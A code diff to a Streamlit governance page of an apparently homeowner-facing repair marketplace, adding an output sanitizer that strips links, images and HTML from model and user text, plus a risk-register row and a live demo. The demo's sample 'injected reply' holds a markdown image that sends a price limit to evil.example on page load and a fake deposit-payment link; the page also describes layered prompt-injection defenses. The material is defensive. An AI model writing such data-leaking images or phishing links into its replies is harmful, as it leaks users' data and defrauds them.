@@ -6,7 +6,7 @@ import streamlit as st
 
 from app.shared import data, governance as gov, llm
 from app.shared.governance import redact
-from app.ui.components import chapter_footer, load_all, mark_visited, md, next_step_link
+from app.ui.components import chapter_footer, load_all, mark_visited, md, next_step_link, safe_md
 
 PAGE = "app_pages/governance.py"
 mark_visited(PAGE)
@@ -18,6 +18,7 @@ with st.container(horizontal=True, gap="small"):
     st.badge("PII redaction working", icon=":material/check_circle:", color="green")
     st.badge("Injection defense working", icon=":material/check_circle:", color="green")
     st.badge("Refusal policy working", icon=":material/check_circle:", color="green")
+    st.badge("Output sanitizer working", icon=":material/check_circle:", color="green")
 st.caption("Identify, assess, mitigate, monitor, respond. These safeguards also fire on the other pages: the "
            "redaction notice on Snap & scope, the refusal on Safety check, both gates on Negotiate.")
 
@@ -64,6 +65,12 @@ with tab_reg:
          "Mitigation": "No payment tool; license check before any hold request; holds approved on FixFair's own "
                        "page; budget and history withheld; call cap; audit log (Outside agents)",
          "Status": "Implemented"},
+        {"Risk": "Model output carries an image or link that leaks data or phishes",
+         "Category": "Prompt injection and jailbreaking", "Stakeholder": "Homeowners",
+         "Harm": "An image URL sends data to an outside site on page load; a fake 'pay here' link",
+         "Mitigation": "Output sanitizer strips images, links, HTML and URLs from all model and user text, at the "
+                       "source and at render; explanations with links fail their check",
+         "Status": "Implemented"},
         {"Risk": "Unlicensed work over $1,000", "Category": "Compliance (A.R.S. 32-1121)",
          "Stakeholder": "Homeowners, AZ Registrar of Contractors", "Harm": "Illegal contract, no recourse",
          "Mitigation": "Code license gate before any deposit", "Status": "Implemented"},
@@ -92,11 +99,11 @@ with tab_pii:
     a, b = st.columns(2, gap="large")
     with a, st.container(border=True, height="stretch"):
         st.markdown("**What the homeowner typed**")
-        st.write(txt)
+        st.write(safe_md(txt))
     with b, st.container(border=True, height="stretch"):
         st.markdown("**What the model receives**")
         shown = re.sub(r"\[(PHONE|EMAIL|ADDRESS|SSN)\]", r":green-background[\1 removed]", clean)
-        st.markdown(shown)
+        st.markdown(safe_md(shown))
     with st.container(horizontal=True, gap="small"):
         if sum(counts.values()):
             for k, v in counts.items():
@@ -131,7 +138,7 @@ with tab_inj:
         st.badge("Layer 2: delimited as data", icon=":material/data_object:", color="green")
         st.badge("Layer 3: instruction hierarchy in every system prompt", icon=":material/account_tree:", color="green")
     for sent in removed:
-        st.markdown(f":red-background[{sent}]")
+        st.markdown(f":red-background[{safe_md(sent)}]")
     with st.expander("What the model actually receives", icon=":material/code:"):
         st.code(f"SYSTEM: ...task instructions...\n{gov.HIERARCHY}\n\nUSER:\n{gov.wrap_untrusted('pro_bio', kept)}",
                 language=None, wrap_lines=True)
@@ -147,6 +154,25 @@ with tab_inj:
                "delimiters, the hierarchy and the code checks sit behind it. Rankings, licenses and labels are never "
                "read from user text.")
 
+    st.subheader("Output sanitizer: no links or images from model text", icon=":material/link_off:")
+    st.caption("If injected text gets a model to write a markdown image, the browser loads its URL the moment the page "
+               "renders, sending whatever is in that URL to an outside site with no click. A link can phish. FixFair never "
+               "needs either in model or user text, so governance.sanitize_markdown removes them everywhere that text "
+               "is shown, and at the source: negotiation messages, the price explanation, memory and outside-agent notes.")
+    reply = st.text_area("A model reply after an injection (edit it)",
+                         "Deal at $335, parts included. ![receipt](https://evil.example/pixel.png?limit=346) "
+                         "[Pay the deposit here](https://evil.example/pay)", height=80, key="sanitize_demo")
+    shown_clean, removed_n = gov.sanitize_markdown(reply)
+    s1, s2 = st.columns(2, gap="large")
+    with s1, st.container(border=True, height="stretch"):
+        st.markdown("**The model wrote**")
+        st.code(reply, language="markdown", wrap_lines=True)
+    with s2, st.container(border=True, height="stretch"):
+        st.markdown("**What the page renders**")
+        st.markdown(md(shown_clean))
+        st.badge(f"{removed_n} link(s), image(s) or tag(s) removed" if removed_n else "Nothing to remove",
+                 icon=":material/link_off:", color="green" if removed_n else "gray")
+
 with tab_queue:
     st.caption("What the platform flags for a person instead of acting on its own. Banning or delisting a pro is "
                "never automated.")
@@ -154,9 +180,9 @@ with tab_queue:
     st.metric("Pros waiting for review", len(queue), border=True)
     for q in queue:
         with st.container(border=True):
-            st.markdown(f"**{q['name']}** ({q['pro_id']})")
+            st.markdown(f"**{safe_md(q['name'])}** ({q['pro_id']})")
             st.badge(q["reason"], icon=":material/flag:", color="orange")
-            st.caption(f"Evidence: {q['evidence']}")
+            st.caption(f"Evidence: {safe_md(q['evidence'])}")
 
 with tab_mon:
     st.subheader("Price fairness by neighborhood", icon=":material/location_on:")
